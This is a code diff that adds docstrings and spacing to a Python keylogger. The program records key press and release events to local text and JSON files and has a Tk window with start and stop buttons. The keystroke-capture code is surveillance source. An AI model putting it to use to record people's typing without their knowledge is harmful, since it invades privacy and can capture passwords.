@@ -15,21 +15,39 @@ flag: bool = False
 keys: str = ""
 now: _dt = _dt.now()
 
+
 def generate_text_log(key: _Any) -> None:
-    
-    # write file
+    """
+    Generates a text log file containing the recorded keystrokes.
+
+    Args:
+        key (Any): The keystroke data to write into the log file.
+    """
+
     with open("./out/key_log.txt", "w+") as KEYS:
         KEYS.write(key)
 
+
 def generate_json_file(used_keys: _Any) -> None:
+    """
+    Generates a JSON log file with keystroke events.
+
+    Args:
+        used_keys (Any): A list of key events to log in JSON format.
+    """
 
     with open("./out/key_log.json", "+wb") as key_log:
         key_list_bytes = _dumps(used_keys).encode()
         key_log.write(key_list_bytes)
 
-def on_press(key: _Any) -> None:
 
-    #handles key press events
+def on_press(key: _Any) -> None:
+    """
+    Handles key press events, logging the pressed or held keys.
+
+    Args:
+        key (Any): The key that was pressed.
+    """
 
     global flag, keys_used, keys
     if not flag:
@@ -42,10 +60,13 @@ def on_press(key: _Any) -> None:
 
 
 def on_release(key: _Any) -> None:
-  
-    # key release events ,updates log 
+    """
+    Handles key release events and updates log files.
 
-    
+    Args:
+        key (Any): The key that was released.
+    """
+
     global flag, keys_used, keys
     keys_used.append({"Released": f"{key}"})
 
@@ -84,6 +105,7 @@ def stop_keylogger():
     label.config(text="Keylogger stopped.")
     start_button.config(state="normal")
     stop_button.config(state="disabled")
+
 
 if __name__ == "__main__":
     root = _Tk()
